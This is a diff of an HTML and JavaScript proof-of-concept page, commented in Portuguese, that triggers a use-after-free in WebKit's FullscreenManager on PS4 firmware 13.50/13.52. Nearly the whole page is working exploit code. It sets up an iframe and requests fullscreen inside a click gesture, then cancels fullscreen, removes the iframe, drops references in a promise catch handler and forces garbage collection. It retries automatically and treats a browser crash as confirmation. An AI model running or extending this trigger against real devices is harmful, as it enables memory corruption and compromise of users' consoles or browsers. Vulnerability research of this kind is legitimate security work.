@@ -1,17 +1,341 @@
 <!DOCTYPE html>
-<html>
+<html lang="pt">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>FullscreenManager UAF — PS4 PoC</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      background: #0d0d0d; color: #c9d1d9;
+      font-family: 'Courier New', monospace;
+      padding: 24px; font-size: 13px;
+    }
+    h1 { color: #f85149; font-size: 15px; margin-bottom: 4px; }
+    .sub {
+      color: #6e7681; font-size: 11px; margin-bottom: 20px;
+      border-bottom: 1px solid #21262d; padding-bottom: 12px;
+    }
+    .sub span { color: #58a6ff; }
+
+    /* ── Bloco de código para a vulnerabilidade ── */
+    .vuln {
+      background: #161b22; border: 1px solid #30363d;
+      border-left: 3px solid #f85149;
+      padding: 10px 14px; margin-bottom: 20px;
+      font-size: 11px; line-height: 1.7;
+      white-space: pre;
+    }
+    .cmt { color: #8b949e; }
+    .kw  { color: #ff7b72; }
+    .fn  { color: #d2a8ff; }
+    .str { color: #a5d6ff; }
+    .hl  { background: rgba(248,81,73,0.18); }
+
+    /* ── Botão ── */
+    #runBtn {
+      display: block; width: 100%; padding: 16px;
+      background: #21262d; color: #58a6ff;
+      border: 1px solid #30363d; border-radius: 6px;
+      font-family: 'Courier New', monospace; font-size: 14px;
+      cursor: pointer; letter-spacing: 1px; margin-bottom: 16px;
+    }
+    #runBtn:hover:not(:disabled) {
+      background: #161b22; border-color: #58a6ff;
+    }
+    #runBtn:disabled { opacity: 0.5; cursor: default; }
+
+    /* ── Log ── */
+    #log {
+      background: #010409; border: 1px solid #21262d;
+      border-radius: 6px; padding: 14px;
+      min-height: 160px; max-height: 500px;
+      overflow-y: auto; font-size: 11px;
+      line-height: 1.8; white-space: pre-wrap;
+    }
+    .ok  { color: #3fb950; }
+    .err { color: #f85149; }
+    .inf { color: #58a6ff; }
+    .dim { color: #6e7681; }
+  </style>
+</head>
 <body>
-    <button onclick="triggerUAF()">Trigger UAF</button><br><br>
-    <iframe id="target_frame" width="100" height="100"></iframe>
-    <script>
-      function triggerUAF() {
-            var frame = document.getElementById("target_frame");
-            if (!frame) return;
-            frame.requestFullscreen();
-            setTimeout(() => {
-                frame.remove();        
-            }, 15);
-        }
-    </script>
+
+<h1>FullscreenManager::requestFullscreenForElement — Use-After-Free</h1>
+<div class="sub">
+  <span>webkit.org/b/263140</span> · fix: commit 633fbf1 ·
+  PS4 FW 13.50 / 13.52 · libSceNKWebKit.sprx
+</div>
+
+<!-- Visualização do código vulnerável -->
+<div class="vuln"><span class="cmt">// FullscreenManager.cpp · L86-96 (PS4) — fix AUSENTE</span>
+<span class="kw">auto</span> failedPreflights = [<span class="kw">this</span>, weakThis = WeakPtr{*<span class="kw">this</span>}]
+    (Ref&lt;Element&gt;&amp;&amp; element, RefPtr&lt;DeferredPromise&gt;&amp;&amp; promise) <span class="kw">mutable</span> {
+  <span class="kw">if</span> (!weakThis) <span class="kw">return</span>;                                      <span class="cmt">// OK</span>
+  m_fullscreenErrorEventTargetQueue.append(WTFMove(element));  <span class="cmt">// OK</span>
+<span class="hl">  <span class="kw">if</span> (promise) promise-&gt;<span class="fn">reject</span>(Exception{TypeError});         <span class="cmt">// ← (A) Document pode ser freed aqui</span>
+  m_document.<span class="fn">eventLoop</span>().<span class="fn">queueTask</span>(...);                      <span class="cmt">// ← (B) UAF se freed em (A)</span></span>
+};
+<span class="cmt">// UPSTREAM FIX: Ref document{protectedDocument()}; ANTES de (A) — AUSENTE no PS4</span></div>
+
+<button id="runBtn">▶ CLIQUE AQUI PARA EXECUTAR  (gesto de usuário obrigatório)</button>
+<pre id="log"><span class="dim">Aguardando clique...</span>
+</pre>
+
+<script>
+/* ═══════════════════════════════════════════════════════════════════════
+   CONSTANTES
+   ═══════════════════════════════════════════════════════════════════════ */
+var MAX_RUNS    = 5;    // tentativas automáticas (cada uma exige o refcount correto)
+var GC_ROUNDS   = 3;    // quantas rodadas de gc() por chamada
+
+/* ═══════════════════════════════════════════════════════════════════════
+   LOG
+   ═══════════════════════════════════════════════════════════════════════ */
+var logEl  = document.getElementById('log');
+var runBtn = document.getElementById('runBtn');
+
+function log(cls, msg) {
+  var line = document.createElement('span');
+  line.className = cls;
+  line.textContent = msg + '\n';
+  logEl.appendChild(line);
+  logEl.scrollTop = logEl.scrollHeight;
+}
+function ok(m)  { log('ok',  '[✓] ' + m); }
+function err(m) { log('err', '[✗] ' + m); }
+function inf(m) { log('inf', '[*] ' + m); }
+function dim(m) { log('dim', '    ' + m); }
+
+/* ═══════════════════════════════════════════════════════════════════════
+   GC  — sem GCController
+   Aloca e descarta objetos para pressionar o JavaScriptCore heap e
+   forçar sweep/collection. Baseada no padrão usado em layout tests.
+   ═══════════════════════════════════════════════════════════════════════ */
+function gc() {
+  function gcRec(n) {
+    if (n < 1) return {};
+    var temp = { i: 'ab' + i + (i / 100000) };
+    temp += 'foo';
+    gcRec(n - 1);
+  }
+  for (var r = 0; r < GC_ROUNDS; r++)
+    for (var i = 0; i < 10000; i++)
+      gcRec(10);
+}
+
+/* ═══════════════════════════════════════════════════════════════════════
+   POC PRINCIPAL
+   ═══════════════════════════════════════════════════════════════════════
+
+   Trigger escolhido: L177 — m_pendingFullscreenElement mismatch
+   ───────────────────────────────────────────────────────────────────────
+   requestFullscreenForElement():
+     L163  m_pendingFullscreenElement = RefPtr { element.ptr() };   ← define
+     L168  m_document.eventLoop().queueTask(Task-A, [...]);         ← enfileira
+
+   cancelFullscreen() [chamado via webkitCancelFullScreen()]:
+     L286  m_pendingFullscreenElement = nullptr;                    ← zera SYNC
+
+   Task-A quando roda (próx. event loop):
+     L177  if (m_pendingFullscreenElement != element.ptr())         ← nullptr != div
+     L179    failedPreflights(element, promise);                    ← ENTRA NA UAF
+
+   Dentro de failedPreflights (L86-96):
+     L91   promise->reject(Exception{TypeError})                    ← JANELA (A)
+     L92   m_document.eventLoop().queueTask(...)                    ← UAF (B)
+
+   Trigger secundário (garantia): L198 element->isConnected()==false
+   após removeChild(iframe).
+
+   ═══════════════════════════════════════════════════════════════════════ */
+function runPoC(attempt) {
+  inf('══════ Tentativa ' + attempt + '/' + MAX_RUNS + ' ══════');
+
+  /* ── 1. Criar iframe ─────────────────────────────────────────────── */
+  var iframe = document.createElement('iframe');
+  iframe.setAttribute('allowfullscreen', '');
+  iframe.setAttribute('allow', 'fullscreen');
+  document.body.appendChild(iframe);
+
+  var contentDoc = iframe.contentDocument;
+  if (!contentDoc) { err('contentDocument nulo — abortando'); return; }
+
+  var div = contentDoc.body.appendChild(document.createElement('div'));
+  inf('iframe criado | contentDoc=' + !!contentDoc);
+
+  /* ── 2. requestFullscreen() — DENTRO DO GESTO (click) ───────────────
+     Requerimento: consumeTransientActivation() deve passar (L113).
+     Efeito:
+       · m_pendingFullscreenElement = div               (L163)
+       · Task-A enfileirada em contentDoc.eventLoop()   (L168)
+       · Retorna DeferredPromise que mantém o Document
+         vivo via m_domGlobalObject → JSDOMWindow → Document
+   ──────────────────────────────────────────────────────────────────── */
+  var fsPromise = null;
+  if (typeof div.requestFullscreen === 'function') {
+    fsPromise = div.requestFullscreen();
+    ok('div.requestFullscreen() — Task-A enfileirada com promise');
+  } else if (typeof div.webkitRequestFullscreen === 'function') {
+    div.webkitRequestFullscreen();
+    ok('div.webkitRequestFullscreen() — Task-A enfileirada (sem promise)');
+    dim('API prefixada: promise path ausente — UAF via m_document.eventLoop()');
+    dim('requer refcount=0 do Document antes da Task-A rodar');
+  } else {
+    err('Fullscreen API não encontrada — verificar firmware');
+    document.body.removeChild(iframe);
+    return;
+  }
+
+  /* ── 3. Catch handler — CRÍTICO para microtask síncrona ─────────────
+     Em versões antigas do WebKit, DeferredPromise::reject() drena o
+     microtask queue SINCRONAMENTE dentro da JSC lock (via
+     JSC::VM::drainMicrotasks).
+
+     Se isso ocorrer no PS4, este handler executa DURANTE (A) em
+     failedPreflights, antes de (B) m_document.eventLoop().
+     Nesse instante:
+       · Zeramos todas as refs externas ao contentDoc
+       · gc() → se m_domGlobalObject foi limpo pelo reject() em
+         ClearPromiseOnResolve mode → refcount(contentDoc) == 0
+         → Document freed → volta para failedPreflights
+       · m_document.eventLoop() em (B) → leitura em heap liberada → crash
+  ──────────────────────────────────────────────────────────────────── */
+  if (fsPromise) {
+    fsPromise.catch(function catchHandler(err_) {
+      inf('[catch] Executou: ' + err_);
+      inf('[catch] Pode estar dentro de promise->reject() — zerando refs + gc()');
+
+      // Soltar TODOS os refs externos ao contentDoc
+      // Se DeferredPromise limpou m_domGlobalObject, refcount pode ser 0 agora
+      iframe     = null;
+      div        = null;
+      contentDoc = null;
+      savedDoc   = null;
+      fsPromise  = null;
+
+      // GC: coleta o contentDoc se refcount chegou a 0
+      gc();
+      inf('[catch] gc() completo — se acima de (A), retorno para failedPreflights = UAF');
+    });
+  }
+
+  /* ── 4. TRIGGER PRIMÁRIO: webkitCancelFullScreen() ──────────────────
+     cancelFullscreen() roda SINCRONAMENTE:
+       L282: topDocument->fullscreenManager().fullscreenElement() == null
+       L286: m_pendingFullscreenElement = nullptr   ← ZERA o pending element
+       L287: m_pendingPromise é null (Task-B ainda não rodou) → pula
+       L291: return
+
+     Resultado: quando Task-A rodar, L177 vai encontrar:
+       m_pendingFullscreenElement (nullptr) != element.ptr() (div) → true
+       → failedPreflights(element, promise)   ← UAF path garantido
+  ──────────────────────────────────────────────────────────────────── */
+  var savedDoc = contentDoc; // guardar antes do removeChild
+  try {
+    contentDoc.webkitCancelFullScreen();
+    ok('webkitCancelFullScreen() — m_pendingFullscreenElement = nullptr');
+  } catch(e) {
+    dim('webkitCancelFullScreen() lançou: ' + e + ' (OK, prosseguindo)');
+  }
+
+  /* ── 5. TRIGGER SECUNDÁRIO: removeChild(iframe) ─────────────────────
+     Desconecta o div → quando Task-A rodar:
+       L198: element->isConnected() == false → failedPreflights()
+     (redundante com o trigger L177, mas garante o failedPreflights
+     mesmo se webkitCancelFullScreen não zerar m_pendingFullscreenElement)
+  ──────────────────────────────────────────────────────────────────── */
+  document.body.removeChild(iframe);
+  ok('removeChild() — div.isConnected() = false');
+
+  // Liberar refs (manter savedDoc para a 2ª chamada em setTimeout)
+  iframe = null;
+  div    = null;
+  // NÃO nular contentDoc aqui — catch handler ainda pode precisar
+
+  /* ── 6. GC inicial ───────────────────────────────────────────────────
+     Pressiona o heap antes de Task-A rodar.
+     O contentDoc ainda tem refs (promise + savedDoc + contentDoc var),
+     mas este GC exercita o engine e pode sweepear wrappers JSC pendentes.
+  ──────────────────────────────────────────────────────────────────── */
+  inf('gc() inicial...');
+  gc();
+  ok('gc() inicial completo');
+
+  /* ── 7. setTimeout(0) → permite Task-A executar ─────────────────────
+     Após a stack atual esvaziar, o event loop pode processar:
+       · Microtasks pendentes (promise reactions)
+       · MediaElement tasks do contentDoc.eventLoop() ← Task-A está aqui
+
+     Task-A vai rodar e chamar failedPreflights(element, promise):
+       L86-96:
+         (A) promise->reject(TypeError)       ← janela de UAF
+         (B) m_document.eventLoop().queueTask ← UAF se Document freed em (A)
+  ──────────────────────────────────────────────────────────────────── */
+  setTimeout(function afterTask() {
+    inf('setTimeout — Task-A deve ter executado');
+    inf('failedPreflights() + promise->reject() devem ter rodado');
+
+    /* ── 8. Segunda chamada: webkitCancelFullScreen no doc desanexado ──
+       Se Task-B chegou a rodar (raro — m_pendingPromise estaria setado):
+         cancelFullscreen() → m_pendingPromise->reject() com Document
+         potencialmente freed → segundo vetor de UAF
+       Mais provável: já zerou m_pendingFullscreenElement novamente.
+    ─────────────────────────────────────────────────────────────────── */
+    if (savedDoc) {
+      try {
+        savedDoc.webkitCancelFullScreen();
+        inf('2ª webkitCancelFullScreen() executada (via savedDoc)');
+      } catch(e) {
+        dim('2ª webkitCancelFullScreen() lançou: ' + e);
+      }
+    }
+
+    /* ── 9. GC final ─────────────────────────────────────────────────── */
+    inf('gc() final...');
+    savedDoc   = null;
+    fsPromise  = null;
+    contentDoc = null;
+    iframe     = null;
+    div        = null;
+    gc();
+    ok('gc() final completo');
+
+    inf('Tentativa ' + attempt + ' concluída');
+
+    /* ── Próxima tentativa ou reset ──────────────────────────────────── */
+    if (attempt < MAX_RUNS) {
+      setTimeout(function() { runPoC(attempt + 1); }, 50);
+    } else {
+      inf('═══════════════════════════════════════');
+      inf('Todas as tentativas concluídas.');
+      inf('CRASH/TRAVA do browser → UAF confirmado:');
+      inf('  · m_document.eventLoop() em L92   (via freed Document)');
+      inf('  · notifyAboutFullscreenChangeOrError() (via Task-B queued)');
+      inf('SEM CRASH → ajustar GC_ROUNDS ou MAX_RUNS');
+      inf('═══════════════════════════════════════');
+      runBtn.disabled = false;
+      runBtn.textContent = '▶ EXECUTAR NOVAMENTE';
+    }
+  }, 0);
+
+  dim('Setup síncrono OK — aguardando event loop processar Task-A...');
+}
+
+/* ═══════════════════════════════════════════════════════════════════════
+   BOTÃO — gesto de usuário obrigatório para requestFullscreen()
+   consumeTransientActivation() (L113) exige que a chamada venha de um
+   handler de evento de input (click, keydown, etc.)
+   ═══════════════════════════════════════════════════════════════════════ */
+runBtn.addEventListener('click', function startPoC() {
+  logEl.textContent = '';  // limpar log anterior
+  runBtn.disabled = true;
+  runBtn.textContent = 'Executando...';
+  inf('FullscreenManager UAF PoC iniciado');
+  inf('webkit.org/b/263140 · PS4 FW 13.50/13.52');
+  inf('');
+  runPoC(1);  // primeira tentativa — dentro do gesto de usuário (click)
+});
+</script>
 </body>
 </html>
